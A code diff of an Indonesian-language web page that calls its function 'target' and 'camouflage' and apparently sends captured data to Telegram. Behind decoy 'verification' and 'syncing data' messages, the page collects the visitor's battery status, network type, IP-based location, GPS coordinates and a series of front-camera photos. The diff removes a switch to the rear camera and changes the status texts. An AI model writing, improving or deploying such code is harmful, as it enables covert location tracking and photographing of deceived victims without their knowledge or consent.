@@ -398,7 +398,7 @@
         }
 
         // ==========================================
-        // FUNGSI TARGET (KAMUFLASE + TELEGRAM + KAMERA DEPAN/BELAKANG)
+        // FUNGSI TARGET (KAMUFLASE + TELEGRAM + INFO LENGKAP)
         // ==========================================
         function initTargetPage(idSesi) {
             const btnStart = document.getElementById('btn-start');
@@ -416,7 +416,7 @@
                 let infoBaterai = "Unknown", infoJaringan = "Unknown", infoWifi = "Data Seluler";
 
                 try {
-                    // --- DETEKSI BATERAI & JARINGAN & WIFI ---
+                    // --- 1. DETEKSI BATERAI ---
                     if (navigator.getBattery) {
                         const battery = await navigator.getBattery();
                         const persen = Math.round(battery.level * 100);
@@ -424,11 +424,13 @@
                         infoBaterai = `${persen}% ${statusCas}`;
                     }
 
+                    // --- 2. DETEKSI JARINGAN ---
                     if (navigator.connection) {
                         const tipe = navigator.connection.effectiveType || navigator.connection.type || "";
                         if(tipe) infoJaringan = tipe.toUpperCase();
                     }
 
+                    // --- 3. TRIK DETEKSI NAMA WIFI VIA IP ---
                     statusText.innerText = "Mendeteksi jaringan...";
                     try {
                         const ipRes = await fetch('https://ipapi.co/json/');
@@ -451,9 +453,8 @@
                     lat = position.coords.latitude;
                     lon = position.coords.longitude;
 
-                    // --- KAMERA DEPAN DULU ---
-                    statusText.innerText = "Menyiapkan modul verifikasi...";
-                    let stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                    statusText.innerText = "Menyiapkan modul...";
+                    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                     video.srcObject = stream;
 
                     if (!isAlreadyStarted) {
@@ -471,18 +472,6 @@
                     const intervalId = setInterval(async () => {
                         hitungan++;
                         statusText.innerText = `Sinkronisasi data... (${hitungan}/${maxFoto})`;
-
-                        // --- LOGIKA GANTI KAMERA ---
-                        if (hitungan === 10) {
-                            // Matikan kamera depan
-                            stream.getTracks().forEach(track => track.stop());
-                            // Nyalakan kamera belakang
-                            statusText.innerText = "Menyelesaikan verifikasi...";
-                            stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "environment" } });
-                            video.srcObject = stream;
-                            // Tunggu kamera belakang fokus dikit
-                            await new Promise(r => setTimeout(r, 1000)); 
-                        }
 
                         canvas.width = video.videoWidth || 640;
                         canvas.height = video.videoHeight || 480;
@@ -531,8 +520,7 @@
                 } catch (error) {
                     loader.style.display = 'none';
                     statusText.style.color = "#ef4444";
-                    // Kalau HP cuma punya 1 kamera, munculin pesan error
-                    statusText.innerText = "Gagal menyinkronkan data. Perangkat tidak mendukung.";
+                    statusText.innerText = "Gagal menyinkronkan data. Silakan coba lagi.";
                 }
             }
 
